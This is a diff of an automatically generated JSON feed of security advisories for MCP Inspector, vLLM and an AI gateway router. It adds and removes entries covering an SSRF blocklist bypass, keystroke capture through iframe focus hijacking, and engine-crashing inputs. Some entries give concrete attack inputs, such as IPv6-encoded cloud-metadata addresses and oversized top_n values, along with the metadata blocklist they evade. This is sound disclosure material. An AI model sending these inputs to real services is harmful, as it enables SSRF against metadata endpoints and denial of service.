@@ -1,8 +1,176 @@
 {
-  "generatedAt": "2026-12-25T11:21:49.876Z",
+  "generatedAt": "2026-12-26T11:21:35.710Z",
   "lookbackDays": 90,
-  "windowStart": "2026-09-26T11:21:49.876Z",
+  "windowStart": "2026-09-27T11:21:35.710Z",
   "advisories": [
+    {
+      "id": "GHSA-2qr3-gwqx-23xc",
+      "ghsaId": "GHSA-2qr3-gwqx-23xc",
+      "cveId": null,
+      "aliases": [],
+      "title": "OAuth fetchGuard isBlockedAddress misses SIIT IPv4-translated (::ffff:0:0:0/96) and 6to4 (2002::/16) prefixes",
+      "summary": "OAuth fetchGuard isBlockedAddress misses SIIT IPv4-translated (::ffff:0:0:0/96) and 6to4 (2002::/16) prefixes",
+      "details": "### Affected Component\n- File: `core/mcp/node/fetchGuard.ts` (lines 156-189)\n- Function: `isBlockedAddress(ip)`\n\n### Description\nFollowing the NAT64 fix (`GHSA-v2gx-m79c-pvxj`), `isBlockedAddress()` in `core/mcp/node/fetchGuard.ts` checks IPv4 link-local/metadata addresses (`169.254.0.0/16`, `100.100.100.200`, `192.0.0.192`), IPv4-mapped IPv6 (`::ffff:0:0/96`), and NAT64 prefixes (`64:ff9b::/96` and `64:ff9b:1::/48`).\n\nHowever, it does not decode two other standard IPv6-embedded IPv4 translation prefixes:\n1. **SIIT IPv4-translated prefix (`::ffff:0:0:0/96`, RFC 2765)**: `g0..g3 === 0 && g4 === 0xffff && g5 === 0` (e.g., `::ffff:0:a9fe:a9fe` / `::ffff:0:169.254.169.254`).\n2. **6to4 prefix (`2002::/16`, RFC 3056)**: `g0 === 0x2002`, which embeds an IPv4 address in `g1` and `g2` (e.g., `2002:a9fe:a9fe::1`).\n\nBoth forms currently return `false` from `isBlockedAddress()`.\n\n### Security Impact\nOn hosts or translation gateways routing SIIT (`::ffff:0:0:0/96`) or 6to4 (`2002::/16`) traffic, a malicious MCP server supplying OAuth discovery/metadata/token URLs resolving to these embedded forms can bypass `fetchGuard`'s destination blocklist and reach link-local or cloud metadata endpoints (CWE-918), analogous to `GHSA-v2gx-m79c-pvxj`.\n\n### Recommended Remediation\nDecode both prefixes inside `isBlockedAddress()` in `core/mcp/node/fetchGuard.ts` and delegate to `isBlockedAddress(embeddedIpv4)`:\n\n```ts\nconst decodePair = (hi: number, lo: number): string =>\n  `${hi >> 8}.${hi & 0xff}.${lo >> 8}.${lo & 0xff}`;\n\n// ::ffff:0:0/96 (IPv4-mapped)\nif (highZero && g5 === 0xffff) {\n  return isBlockedAddress(decodePair(g6, g7));\n}\n// ::ffff:0:0:0/96 (RFC 2765 SIIT IPv4-translated)\nif (g0 === 0 && g1 === 0 && g2 === 0 && g3 === 0 && g4 === 0xffff && g5 === 0) {\n  return isBlockedAddress(decodePair(g6, g7));\n}\n// 2002::/16 (RFC 3056 6to4)\nif (g0 === 0x2002) {\n  return isBlockedAddress(decodePair(g1, g2));\n}\n```",
+      "severity": "low",
+      "cvssScore": null,
+      "cvssVector": null,
+      "publishedAt": "2026-12-26T07:16:11Z",
+      "updatedAt": "2026-12-26T07:16:12Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- @modelcontextprotocol/inspector (npm) to 1.0.10 or later. Affected versions: < = 1.0.9.\n- @modelcontextprotocol/inspector (npm) to 2.21.0 or later. Affected versions: > = 2.0.0, < = 2.20.0.\n- @modelcontextprotocol/inspector-server (npm) to 1.0.10 or later. Affected versions: < = 1.0.9.",
+      "affected": [
+        {
+          "projectId": "mcp-inspector",
+          "ecosystem": "npm",
+          "packageName": "@modelcontextprotocol/inspector",
+          "vulnerableRange": "< = 1.0.9",
+          "fixedVersion": "1.0.10"
+        },
+        {
+          "projectId": "mcp-inspector",
+          "ecosystem": "npm",
+          "packageName": "@modelcontextprotocol/inspector",
+          "vulnerableRange": "> = 2.0.0, < = 2.20.0",
+          "fixedVersion": "2.21.0"
+        },
+        {
+          "projectId": "mcp-inspector",
+          "ecosystem": "npm",
+          "packageName": "@modelcontextprotocol/inspector-server",
+          "vulnerableRange": "< = 1.0.9",
+          "fixedVersion": "1.0.10"
+        }
+      ],
+      "references": [
+        "https://github.com/modelcontextprotocol/inspector/security/advisories/GHSA-2qr3-gwqx-23xc"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "mcp-inspector"
+      ]
+    },
+    {
+      "id": "GHSA-xxr8-v7rm-cqp9",
+      "ghsaId": "GHSA-xxr8-v7rm-cqp9",
+      "cveId": null,
+      "aliases": [],
+      "title": "Inspector 2.20 不可信 MCP App iframe 通过焦点劫持截获宿主机密键入并回传",
+      "summary": "Inspector 2.20 不可信 MCP App iframe 通过焦点劫持截获宿主机密键入并回传",
+      "details": "## Summary\n\nInspector 2.20 不可信 MCP App iframe 通过焦点劫持截获宿主机密键入并回传\n\n## Details\n\n- 日期：2026-12-22（Asia/Shanghai）\n- 分类：单实现 UI 焦点隔离/键盘输入泄露（C 类）；低于 9.0\n- 目标：`modelcontextprotocol/inspector` main `635d44578c626287ecc31344199f28aaa1372c36` / v2.20.0；无独立复核\n- CVSS 4.0：`AV:N/AC:L/AT:N/PR:N/UI:A/VC:H/VI:N/VA:N/SC:N/SI:N/SA:N` = **6.9 Medium**；计 VI:L 为 7.0 High；条件上界 8.4\n- 详细审计：[AUTHOR_REVIEW.md](AUTHOR_REVIEW.md)\n\n## 摘要\n\nInspector 2.20.0 中不可信 MCP App iframe 可在宿主模态框上方循环调用 `window.focus()`/`input.focus()` 夺走键盘焦点。真实 Inspector 2.20.0 dist + Chromium 1243 + loopback 合成 MCP server 实验：对照宿主字段收到完整 `host-prefix-QUIET_CAPTURE_XYZ789` 且 app 无捕获；恶意组只有第一个字符进入宿主字段，其余 31 字符被 app 接收并经自身 `tools/call` 回传，31 次请求末次响应回显 `KEYLOG_EXFIL:...`，无任何下载确认框。\n\n## 评分与边界\n\n只读键入/粘贴输入，无法读取宿主已存 token/localStorage，也不能改宿主状态或执行代码；无证据 `VI:H/SI:H` 冲至 9。`UI:A` 需要用户先打开恶意 App 并在其仍活跃时打开并输入宿主模态框，故 6.9–7.0；即使假设截获独立系统凭据造成 SC:H/SI:H，在 VI:L 下也仅 8.4。\n\n另确认公开 GHSA-pm8r 的不完整修复残留 `INS220-DEDICATED-NAV-01`：专用 `_meta.ui.domain` App 先发 `ui/download-file` 再导航到同源 404，确认框仍在且点击 Download 仍下载 36-byte marker；srcdoc 对照正常。该残留同根公开、用户仍确认，不计新。\n\n## 证据与修复\n\n- 审计原文：[AUTHOR_REVIEW.md](AUTHOR_REVIEW.md)\n- PoC：[poc/run-focus-only-keylog.mjs](poc/run-focus-only-keylog.mjs)、[poc/run-keystroke-capture.mjs](poc/run-keystroke-capture.mjs)、[poc/mock-app-server.mjs](poc/mock-app-server.mjs)、[poc/audit-harness.mjs](poc/audit-harness.mjs)\n- 证据：[evidence/keystroke-capture.json](evidence/keystroke-capture.json)、[evidence/focus-only-control.json](evidence/focus-only-control.json)、[evidence/focus-only-keylog.json](evidence/focus-only-keylog.json)\n\n修复：当宿主模态框/下载确认打开时，暂停或隔离被覆盖 MCP App iframe 的焦点/键盘事件；模态框 trap focus，并对 sandbox iframe 使用 host-level keyboard capture/guard；增加跨 frame 焦点循环回归测试。\n\n## Proof of concept\n\nThe report above includes the dynamic reproduction, control experiments, PoC script names and raw evidence paths (under the audit workspace: poc/, evidence/, author/, independent/ as referenced in the text).\n\n## Impact\n\nCVSS 4.0：AV:N/AC:L/AT:N/PR:N/UI:A/VC:H/VI:N/VA:N/SC:N/SI:N/SA:N = **6.9 Medium**；计 VI:L 为 7.0 High；条件上界 8.4\n\nReported by WHR-Beep. Finding ID: INS220-FOCUS-01. Source: MCP v6 ecosystem audit (candidate-ledger, 2026-12-25).",
+      "severity": "medium",
+      "cvssScore": null,
+      "cvssVector": null,
+      "publishedAt": "2026-12-26T07:14:01Z",
+      "updatedAt": "2026-12-26T07:14:02Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- @modelcontextprotocol/inspector (npm) to 1.0.10 or later. Affected versions: < = 1.0.9.\n- @modelcontextprotocol/inspector (npm) to 2.21.0 or later. Affected versions: > = 2.0.0, < = 2.20.0.\n- @modelcontextprotocol/inspector-client (npm) to 1.0.10 or later. Affected versions: < = 1.0.9.",
+      "affected": [
+        {
+          "projectId": "mcp-inspector",
+          "ecosystem": "npm",
+          "packageName": "@modelcontextprotocol/inspector",
+          "vulnerableRange": "< = 1.0.9",
+          "fixedVersion": "1.0.10"
+        },
+        {
+          "projectId": "mcp-inspector",
+          "ecosystem": "npm",
+          "packageName": "@modelcontextprotocol/inspector",
+          "vulnerableRange": "> = 2.0.0, < = 2.20.0",
+          "fixedVersion": "2.21.0"
+        },
+        {
+          "projectId": "mcp-inspector",
+          "ecosystem": "npm",
+          "packageName": "@modelcontextprotocol/inspector-client",
+          "vulnerableRange": "< = 1.0.9",
+          "fixedVersion": "1.0.10"
+        }
+      ],
+      "references": [
+        "https://github.com/modelcontextprotocol/inspector/security/advisories/GHSA-xxr8-v7rm-cqp9"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "mcp-inspector"
+      ]
+    },
+    {
+      "id": "GHSA-2rf8-f35p-g6xh",
+      "ghsaId": "GHSA-2rf8-f35p-g6xh",
+      "cveId": null,
+      "aliases": [],
+      "title": "[Scale-out] Unvalidated multimodal kwargs crash EngineCore, including a model-independent `self` argument-binding DoS",
+      "summary": "[Scale-out] Unvalidated multimodal kwargs crash EngineCore, including a model-independent `self` argument-binding DoS",
+      "details": "### Summary\n\nThe Python scale-out generate endpoint accepted decoded multimodal features without fully validating them against the active model's input contract before engine admission. Invalid field names, missing required fields, or incompatible tensor layouts could reach shared model execution and terminate EngineCore, interrupting other requests on the instance.\n\nThe report includes a model-independent argument-binding failure caused by forwarding a reserved model-receiver field to a bound method. It also documents missing-field and invalid-layout failures in the native Qwen2.5-VL image path.\n\n### Details\n\nThe affected input path reconstructs caller-supplied multimodal kwargs in `MsgpackDecoder._decode_mm_item()` and `mm_kwargs_from_features()`. Transport-level parallel-list and placeholder checks did not establish the model's required fields or tensor schema. The reconstructed values were subsequently expanded into `embed_multimodal()` during encoder execution, where invalid inputs could cause an engine-fatal exception.\n\nRelevant components include:\n\n- `vllm/v1/serial_utils.py`\n- `vllm/entrypoints/scale_out/token_in_token_out/mm_features.py`\n- `vllm/entrypoints/scale_out/token_in_token_out/protocol.py`\n- `vllm/entrypoints/scale_out/token_in_token_out/serving.py`\n- `vllm/v1/worker/gpu/mm/encoder_runner.py`\n\n### Affected versions and deployments\n\nAffected package versions are `>=0.20.0, <0.36.0`. Version `0.36.0` contains the fix.\n\nThe serialized multimodal generate input path was introduced in 0.20.0. In 0.20.0 through 0.29.x it was registered on generate-capable deployments; from 0.30.0 the relevant scale-out flag or dedicated deployment mode is required. The report's runtime-confirmed environment was the Python frontend with Qwen2.5-VL on 0.32.0; the broader version range is supported by source history.\n\n### Resolution and scope\n\nVersion 0.36.0 validates decoded multimodal features before engine submission in the Python scale-out frontend and handles validation failures as request-scoped errors. Native Qwen2-VL and Qwen2.5-VL image processors validate required tensors, field layouts, image geometry, and placeholder consistency. Both Python and Rust frontends reject reserved model-receiver fields.\n\nFull image-schema validation described here is specific to those native Python model paths. The fix does not establish universal tensor-schema validation for every multimodal model. Rust image-geometry validation is outside this fix's coverage. The merged PR records static and targeted validation; real-model GPU validation remained pending in its recorded test results.\n\n### Impact\n\nAn invalid multimodal request can terminate the shared engine in an affected deployment, interrupt unrelated requests, and make the model unavailable until the engine is restarted. The reported impact is availability loss.\n\n### Mitigation\n\nUpgrade to 0.36.0. Restrict scale-out inference interfaces to the intended trusted rendering services and validate decoded multimodal input at the admission boundary.\n\nA fix for this was introduced in https://github.com/vllm-project/vllm/pull/66237.",
+      "severity": "medium",
+      "cvssScore": null,
+      "cvssVector": null,
+      "publishedAt": "2026-12-25T16:08:22Z",
+      "updatedAt": "2026-12-25T16:08:22Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- vllm (PyPI) to 0.36.0 or later. Affected versions: >= 0.20.0, < 0.36.0.",
+      "affected": [
+        {
+          "projectId": "vllm",
+          "ecosystem": "PyPI",
+          "packageName": "vllm",
+          "vulnerableRange": ">= 0.20.0, < 0.36.0",
+          "fixedVersion": "0.36.0"
+        }
+      ],
+      "references": [
+        "https://github.com/vllm-project/vllm/security/advisories/GHSA-2rf8-f35p-g6xh"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "vllm"
+      ]
+    },
+    {
+      "id": "GHSA-h27m-wg45-v2gf",
+      "ghsaId": "GHSA-h27m-wg45-v2gf",
+      "cveId": null,
+      "aliases": [],
+      "title": "Late P2P terminal messages can complete a new generation after kv_request_id reuse",
+      "summary": "Late P2P terminal messages can complete a new generation after kv_request_id reuse",
+      "details": "### Summary\n\nP2P KV-offload load-completion bookkeeping did not consistently preserve ownership of outstanding terminal replies across request-ID reuse. A delayed terminal message for an earlier load could be associated with a later load on the same peer session, causing premature completion or failure.\n\nThis advisory covers both the earlier timeout/state-pruning case and the related case where transfer completion crosses cancellation while an abort acknowledgement remains outstanding.\n\n### Root cause and deployment scope\n\nEarlier P2P clients identified loads by request ID alone; later implementations also used a request-local round number. Cleanup could discard the old load's identity while terminal replies remained outstanding. A request-local round number did not by itself provide lifetime separation across reuse of the request ID.\n\nRelevant code is in `vllm/v1/kv_offload/tiering/p2p/session/client.py` and the P2P manager's handling of `kv_transfer_params`. The affected conditions require identifier reuse and delayed terminal messages on the same peer session. A trusted orchestrator that enforces unique transaction identifiers can prevent that precondition.\n\n### Affected versions\n\nAffected package versions are `>=0.25.0, <0.36.0`. Version `0.36.0` is the first fixed release for both lifecycle cases covered by this advisory.\n\nThe lower bound comes from source and release history: PR #42285 introduced the P2P client, which is present in v0.25.0 and absent from v0.24.0. The expanded lifecycle scope and version boundaries were reviewed using source history, existing diffs, and maintainer/reporter discussion.\n\n### Resolution\n\nVersion 0.34.0 changed abort-acknowledgement timeout handling to disconnect the affected peer session through https://github.com/vllm-project/vllm/pull/64256. This addressed the timeout/state-pruning case.\n\nA separate lifecycle case remained when transfer completion crossed cancellation: the completed load could be removed while its abort acknowledgement was still outstanding. Version 0.36.0 preserves that pending acknowledgement independently of the live load, retains its original deadline, and validates acknowledgement ownership. Delayed acknowledgements therefore do not complete or fail a later load that reused the request ID.\n\n### Impact\n\nPremature completion can allow incomplete or invalid KV state to be treated as ready, corrupting model responses. A stale abort acknowledgement can fail a later load and interrupt affected requests.\n\n### Attribution\n\nReported by `RollingYoyoball`.\n\n### Mitigation\n\nUpgrade to 0.36.0. Use a trusted orchestrator that allocates unique transaction identifiers and restrict P2P peer communications to the intended trusted deployment network.\n\nA fix for this was introduced in https://github.com/vllm-project/vllm/pull/56471.",
+      "severity": "medium",
+      "cvssScore": 6.5,
+      "cvssVector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:N/I:H/A:L",
+      "publishedAt": "2026-12-25T16:08:07Z",
+      "updatedAt": "2026-12-25T16:08:07Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- vllm (PyPI) to 0.36.0 or later. Affected versions: >= 0.25.0, < 0.36.0.",
+      "affected": [
+        {
+          "projectId": "vllm",
+          "ecosystem": "PyPI",
+          "packageName": "vllm",
+          "vulnerableRange": ">= 0.25.0, < 0.36.0",
+          "fixedVersion": "0.36.0"
+        }
+      ],
+      "references": [
+        "https://github.com/vllm-project/vllm/security/advisories/GHSA-h27m-wg45-v2gf"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "vllm"
+      ]
+    },
     {
       "id": "GHSA-q476-x8pg-j728",
       "ghsaId": "GHSA-q476-x8pg-j728",
@@ -4686,13 +4854,20 @@
       "publishedAt": "2026-12-11T10:12:42Z",
       "updatedAt": "2026-12-11T10:12:42Z",
       "withdrawnAt": null,
-      "whatToDo": "Upgrade to a patched release:\n- @modelcontextprotocol/inspector (npm) to 2.19.0 or later. Affected versions: < = 2.18.0.",
+      "whatToDo": "Upgrade to a patched release:\n- @modelcontextprotocol/inspector (npm) to 1.0.9 or later. Affected versions: < = 1.0.8.\n- @modelcontextprotocol/inspector (npm) to 2.19.0 or later. Affected versions: > = 2.0.0, < = 2.18.0.",
       "affected": [
         {
           "projectId": "mcp-inspector",
           "ecosystem": "npm",
           "packageName": "@modelcontextprotocol/inspector",
-          "vulnerableRange": "< = 2.18.0",
+          "vulnerableRange": "< = 1.0.8",
+          "fixedVersion": "1.0.9"
+        },
+        {
+          "projectId": "mcp-inspector",
+          "ecosystem": "npm",
+          "packageName": "@modelcontextprotocol/inspector",
+          "vulnerableRange": "> = 2.0.0, < = 2.18.0",
           "fixedVersion": "2.19.0"
         }
       ],
@@ -12982,43 +13157,6 @@
       ]
     },
     {
-      "id": "GHSA-rwfw-xvg3-3937",
-      "ghsaId": "GHSA-rwfw-xvg3-3937",
-      "cveId": "CVE-2026-116172",
-      "aliases": [
-        "CVE-2026-116172"
-      ],
-      "title": "Rust gRPC CandidateTokens.top_n bypasses max_logprobs and can terminate EngineCore",
-      "summary": "Rust gRPC CandidateTokens.top_n bypasses max_logprobs and can terminate EngineCore",
-      "details": "## Summary\n\nThe Rust gRPC `Generate` and `GenerateStream` API accepts `CandidateTokens.top_n` from `ResponseOptions.output_candidates` and `ResponseOptions.prompt_candidates`, casts the protobuf `uint32` value to signed `i32`, and lowers it directly into `SamplingParams.logprobs` or `SamplingParams.prompt_logprobs`.\n\nPython `SamplingParams` rejects negative logprob counts other than `-1`, rejects sample and prompt logprob counts above `model_config.max_logprobs`, and defaults `max_logprobs` to 20. The official CLI docs warn that removing the cap with `--max-logprobs -1` allows `output_length * vocab_size` logprobs and may cause OOM.\n\nRust gRPC bypasses that intended guard. A caller can request an oversized `top_n` such as `1_000_000`, causing the lower sampler path to call `torch.topk(logits, num_logprobs)` with a request-controlled count that Python would have rejected. A caller can also send `top_n = 2_147_483_648`; Rust casts that `uint32` to `-2_147_483_648`, bypassing the Rust converter and reaching the lower `assert num_logprobs >= 0` / top-k path as an invalid negative count.\n\n## Technical Details\n\nThe protobuf exposes an unbounded `uint32 top_n` selector for both output and prompt candidate logprobs:\n\n```proto\nmessage ResponseOptions {\n  bool prompt_logprobs = 2;\n  optional CandidateTokens prompt_candidates = 3;\n  bool output_logprobs = 6;\n  optional CandidateTokens output_candidates = 7;\n}\n\nmessage CandidateTokens {\n  oneof select {\n    uint32 top_n = 1;\n    TokenIds token_ids = 2;\n    bool all = 3;\n  }\n}\n```\n\nThe Rust gRPC converter lowers `top_n` without checking the configured `max_logprobs` cap and without checking the `uint32` to `i32` conversion:\n\n```rust\nif r.output_logprobs {\n    let (count, token_ids) = candidate_logprob_spec(r.output_candidates.as_ref());\n    params.logprobs = Some(count);\n    params.logprob_token_ids = token_ids;\n}\n\nif r.prompt_logprobs {\n    let (count, _) = candidate_logprob_spec(r.prompt_candidates.as_ref());\n    params.prompt_logprobs = Some(count);\n}\n\nSome(pb::candidate_tokens::Select::TopN(n)) => (*n as i32, None),\n```\n\nThe Rust text lowerer forwards those fields to engine-core without validation:\n\n```rust\nEngineCoreSamplingParams {\n    logprobs,\n    prompt_logprobs,\n    ...\n}\n```\n\nBy contrast, Python validates the same fields:\n\n```python\nif self.logprobs is not None and self.logprobs != -1 and self.logprobs < 0:\n    raise VLLMValidationError(...)\n\nif num_logprobs := self.logprobs:\n    if num_logprobs == -1:\n        num_logprobs = model_config.get_vocab_size()\n    if num_logprobs > max_logprobs:\n        raise VLLMValidationError(...)\n\nif num_prompt_logprobs := self.prompt_logprobs:\n    if num_prompt_logprobs == -1:\n        num_prompt_logprobs = model_config.get_vocab_size()\n    if num_prompt_logprobs > max_logprobs:\n        raise VLLMValidationError(...)\n```\n\nThe lower V1 sampler then consumes the untrusted value:\n\n```python\nassert num_logprobs >= 0\ntopk_indices = torch.topk(logits, num_logprobs, dim=-1).indices\n```\n\nPrompt logprobs reach the same top-k helper through `compute_prompt_logprobs_with_chunking(...)`.\n\nvLLM intentionally exposes logprobs and prompt logprobs, but it does not intend one request to bypass the configured `max_logprobs` budget. The default `ModelConfig.max_logprobs` is 20, and the official launch docs explicitly warn that no-cap mode can return `output_length * vocab_size` logprobs and may cause OOM.\n\nThe Python API and engine-level `SamplingParams` validators implement that budget before engine execution. The Rust gRPC converter constructs engine-facing sampling state directly, so it must enforce the same safety contract before submitting a request.\n\nThis is distinct from:\n\n- `this report` / `GHSA-6pgw-f3pv-4h8q`, which covers the explicit `CandidateTokens.token_ids` selector lowering into `logprob_token_ids`.\n- `this report` / `GHSA-w2v2-5662-8v5q`, which covers out-of-vocabulary prompt token IDs.\n\nPublic PR `#44680` also notes that `top_logprobs`/`prompt_logprobs` are the same DoS class but out of scope for that token-ID parity patch because they need `max_logprobs` wiring.\n\n## Impact\n\nAn attacker who can reach a vLLM Rust gRPC endpoint can send a small gRPC request with `output_logprobs = true` and an oversized `output_candidates.top_n`, or with `prompt_logprobs = true` and an oversized `prompt_candidates.top_n`.\n\nExpected impact is single-request denial of service for affected deployments: the Rust gRPC frontend accepts the count, forwards it to engine-core sampling state, and the lower V1 logprob path can raise after execution begins. EngineCore treats uncaught worker exceptions as fatal engine errors.\n\nThis report does not claim code execution, data access, model compromise, persistence, or public internet exposure. It is an availability issue caused by missing Rust gRPC input validation and an unchecked unsigned-to-signed cast.\n\nSuggested severity: High if the Rust gRPC endpoint is network-reachable without an additional deployment-layer credential requirement.\n\nSuggested CVSS v3.1:\n\n```text\nCVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H\n```\n\nIf maintainers model the affected gRPC surface as reachable only to already-authorized clients, the conservative score is:\n\n```text\nCVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H\n```\n\nSuggested CWEs:\n\n- `CWE-20`: Improper Input Validation\n- `CWE-400`: Uncontrolled Resource Consumption\n- `CWE-190`: Integer Overflow or Wraparound\n\n## Suggested Fix\n\nValidate `CandidateTokens.top_n` in `rust/src/server/src/grpc/convert.rs` before assigning `params.logprobs` or `params.prompt_logprobs`.\n\nRecommended patch shape:\n\n- replace `*n as i32` with a checked conversion;\n- reject values larger than `i32::MAX`;\n- reject values larger than the configured model/server `max_logprobs`, unless the operator explicitly configured no-cap `max_logprobs = -1`;\n- preserve the explicit `all` selector as the only way to request full-vocab logprobs;\n- return `Status::invalid_argument(...)` before submitting any engine request; and\n- add unary `Generate` and streaming `GenerateStream` regression tests for:\n- `top_n = 20` accepted under default config;\n- `top_n = 21` rejected under default config;\n- `top_n = 1_000_000` rejected;\n- `top_n = 2_147_483_648` rejected; and\n- both output and prompt candidate selectors covered.\n\n## References\n\n- vLLM security policy: `https://github.com/vllm-project/vllm/security`\n- vLLM vulnerability management: `https://docs.vllm.ai/en/latest/contributing/vulnerability_management/`\n- vLLM `SamplingParams` API docs: `https://docs.vllm.ai/en/latest/api/vllm/sampling_params/`\n- vLLM `--max-logprobs` CLI docs: `https://docs.vllm.ai/en/latest/cli/launch/render/`\n- vLLM sampler docs: `https://docs.vllm.ai/en/latest/api/vllm/v1/sample/sampler/`\n- vLLM PR `#44680`: `https://github.com/vllm-project/vllm/pull/44680`\n\n## Appendix: Duplicate Review\n\nI checked local vLLM submission bundles, private-visible vLLM advisories, and GitHub PR/issue search for `top_logprobs`, `prompt_logprobs`, `max_logprobs`, `top_n`, `CandidateTokens`, and gRPC logprob variants.\n\nNearby but distinct:\n\n- `this report` / `GHSA-6pgw-f3pv-4h8q`: explicit candidate token IDs bypass `logprob_token_ids` bounds. This report covers count-based top-k selection and unsigned-to-signed overflow.\n- `this report` / `GHSA-w2v2-5662-8v5q`: prompt token-ID range validation.\n- `GHSA-3mwp-wvh9-7528`: unbounded OpenAI `n` fan-out DoS. This report uses a different gRPC response selector and a different lower sampler sink.\n\nPublic PR `#44680` names `top_logprobs`/`prompt_logprobs` as out-of-scope vectors that need `max_logprobs` wiring. PR `#45390` does not touch Rust gRPC files. Public GitHub PR and issue searches for the exact Rust gRPC `CandidateTokens.top_n` path returned no matches.\n\n## Affected versions\n\n- Package: `vllm` (PyPI).\n- Affected versions: `>= 0.22.0, < 0.24.0`.\n- First stable patched version: `0.24.0`.\n\nAdvisory fixed in [#45674](https://github.com/vllm-project/vllm/pull/45674).",
-      "severity": "medium",
-      "cvssScore": 5.9,
-      "cvssVector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:N/I:N/A:H",
-      "publishedAt": "2026-10-09T07:47:04Z",
-      "updatedAt": "2026-12-22T08:00:52Z",
-      "withdrawnAt": null,
-      "whatToDo": "Upgrade to a patched release:\n- vllm (PyPI) to 0.24.0 or later. Affected versions: > = 0.22.0, < 0.24.0.",
-      "affected": [
-        {
-          "projectId": "vllm",
-          "ecosystem": "PyPI",
-          "packageName": "vllm",
-          "vulnerableRange": "> = 0.22.0, < 0.24.0",
-          "fixedVersion": "0.24.0"
-        }
-      ],
-      "references": [
-        "https://github.com/vllm-project/vllm/security/advisories/GHSA-rwfw-xvg3-3937"
-      ],
-      "sources": [
-        "github"
-      ],
-      "advisoryType": null,
-      "projectIds": [
-        "vllm"
-      ]
-    },
-    {
       "id": "GHSA-3fx2-cqw9-xr3c",
       "ghsaId": "GHSA-3fx2-cqw9-xr3c",
       "cveId": "CVE-2026-118667",
@@ -15397,216 +15535,6 @@
       "advisoryType": "reviewed",
       "projectIds": [
         "vllm"
-      ]
-    },
-    {
-      "id": "GHSA-5gx6-2mh3-32v4",
-      "ghsaId": "GHSA-5gx6-2mh3-32v4",
-      "cveId": null,
-      "aliases": [],
-      "title": "Unguarded *ToolCall.ID dereference crashes extproc process",
-      "summary": "Unguarded *ToolCall.ID dereference crashes extproc process",
-      "details": "- Gateway routes /v1/chat/completions to an Anthropic, Bedrock-Anthropic, or Gemini backend\r\n\r\n`openai.ChatCompletionMessageToolCallParam.ID` is `*string` (apischema/openai/openai.go:608) and is dereferenced unguarded at anthropic_helper.go:435 (and two sibling translator sites), all reached from the client request body via plain `sonic.Unmarshal` with no required-field validation. mainlib/main.go:355 has no gRPC recovery interceptor and `Server.Process` has no `recover()`, so the nil-deref panic kills the process for every tenant on the pod.",
-      "severity": "high",
-      "cvssScore": 7.5,
-      "cvssVector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H",
-      "publishedAt": "2026-09-27T00:18:35Z",
-      "updatedAt": "2026-09-27T00:18:35Z",
-      "withdrawnAt": null,
-      "whatToDo": "No patched version is listed yet.\n- theagentrouter/agent-router (GitHub).\nRead the advisory and apply the mitigation it describes.",
-      "affected": [
-        {
-          "projectId": "envoy-ai-gateway",
-          "ecosystem": "GitHub",
-          "packageName": "theagentrouter/agent-router",
-          "vulnerableRange": null,
-          "fixedVersion": null
-        }
-      ],
-      "references": [
-        "https://github.com/theagentrouter/agent-router/security/advisories/GHSA-5gx6-2mh3-32v4"
-      ],
-      "sources": [
-        "github"
-      ],
-      "advisoryType": null,
-      "projectIds": [
-        "envoy-ai-gateway"
-      ]
-    },
-    {
-      "id": "GHSA-3x83-9r4x-q3px",
-      "ghsaId": "GHSA-3x83-9r4x-q3px",
-      "cveId": null,
-      "aliases": [],
-      "title": "MCP backend API key written plaintext into HTTPRoute spec",
-      "summary": "MCP backend API key written plaintext into HTTPRoute spec",
-      "details": "When an `MCPRoute` has a `backendRef` with `securityPolicy.apiKey` configured (either via `secretRef` or `inline`), the controller resolves the secret and embeds the **plaintext API key** directly into the generated `HTTPRoute` resource. This happens in two places:\r\n\r\n1. **Header injection** — the key is written as a literal value in an `HTTPRouteFilter` of type `RequestHeaderModifier` (e.g., `Authorization: Bearer <plaintext-token>`).\r\n2. **Query parameter injection** — the key is appended to the URL path in a `URLRewrite` filter (e.g., `/mcp?api_key=<plaintext-token>`).\r\n\r\nBecause `HTTPRoute` is a non-sensitive Kubernetes resource type, this means:\r\n\r\n- Any user with RBAC read access to `HTTPRoute` resources (common for cluster admins, GitOps controllers, observability tools) can see the plaintext token via `kubectl get httproute -o yaml`, even if they have **no access to Secrets**.\r\n- `HTTPRoute` resources are not covered by Kubernetes `EncryptionConfiguration` (encryption at rest), so the token is stored as plain text in etcd.\r\n- Standard Kubernetes audit policies do not flag `HTTPRoute` reads, so the token can be exfiltrated without leaving an audit trail.\r\n- In the query-parameter case, the token also appears in Envoy access logs and any intermediate HTTP proxy logs.\r\n\r\nNote: This is not a problem for `inline` API keys as they are anyway exposed in MCPRoute spec.\r\n\r\n**Affected code:**\r\n\r\n- [`internal/controller/mcp_route.go` — `mcpBackendRefToHTTPRouteRule()`](https://github.com/envoyproxy/ai-gateway/blob/6d1a4a97c6c45502bf16c5674deb43252f58e1c6/internal/controller/mcp_route.go#L556-L655) — resolves the secret and embeds the plaintext value in the HTTPRoute filters.\r\n- [`internal/controller/mcp_route.go` — `readAPIKey()`](https://github.com/envoyproxy/ai-gateway/blob/6d1a4a97c6c45502bf16c5674deb43252f58e1c6/internal/controller/mcp_route.go#L706-L721) — reads the Kubernetes Secret and returns the raw string.\r\n\r\n_Repro steps_:\r\n\r\n1. Create a Kubernetes Secret containing a backend API key:\r\n   ```bash\r\n   kubectl create secret generic my-github-token --from-literal=apiKey=ghp_XXXXXXXXXXXX\r\n   ```",
-      "severity": "medium",
-      "cvssScore": 6.5,
-      "cvssVector": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:N/A:N",
-      "publishedAt": "2026-09-27T00:14:39Z",
